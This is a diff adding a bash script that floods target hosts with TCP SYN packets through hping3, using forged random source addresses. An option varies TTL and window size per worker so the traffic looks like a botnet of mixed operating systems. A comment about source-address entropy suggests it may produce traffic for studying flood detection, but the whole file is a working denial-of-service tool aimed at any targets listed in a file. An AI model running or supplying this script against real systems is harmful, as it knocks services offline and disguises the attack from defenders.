@@ -1,0 +1,41 @@
+#!/bin/bash
+# Randomised source address flood. Every packet carries a fresh forged source
+# (hping3 --rand-source), so address entropy rises instead of falling.
+#
+# mode fixed:  one TTL and one TCP window for every worker (one attack tool).
+# mode varied: each worker uses its own TTL and window size, the way a botnet
+#              of different operating systems and hop counts would look.
+#
+# Usage: ./attack_rand_spoof [targets_file] [duration_seconds] [fixed|varied]
+
+TARGETS_FILE="${1:-/root/targets.txt}"
+DURATION="${2:-150}"
+MODE="${3:-varied}"
+
+mapfile -t TARGETS < "$TARGETS_FILE"
+TTLS=(32 48 53 57 64 109 117 121 128 245)
+WINDOWS=(512 1024 5840 8192 14600 29200 64240 65535)
+
+PIDS=()
+i=0
+for target in "${TARGETS[@]}"; do
+    dst_ip="${target%%:*}"
+    dst_port="${target##*:}"
+    for w in 1 2 3; do
+        if [ "$MODE" = fixed ]; then
+            ttl=64; win=29200
+        else
+            ttl="${TTLS[$(( (i * 3 + w) % ${#TTLS[@]} ))]}"
+            win="${WINDOWS[$(( (i * 5 + w) % ${#WINDOWS[@]} ))]}"
+        fi
+        hping3 -S -p "$dst_port" --rand-source --ttl "$ttl" -w "$win" --faster "$dst_ip" \
+            > "/tmp/rand_spoof_${i}_${w}.log" 2>&1 &
+        PIDS+=($!)
+    done
+    i=$((i + 1))
+done
+
+echo "Started ${#PIDS[@]} randomised source workers (mode $MODE) for ${DURATION}s."
+sleep "$DURATION"
+kill "${PIDS[@]}" 2>/dev/null || true
+echo "Done."
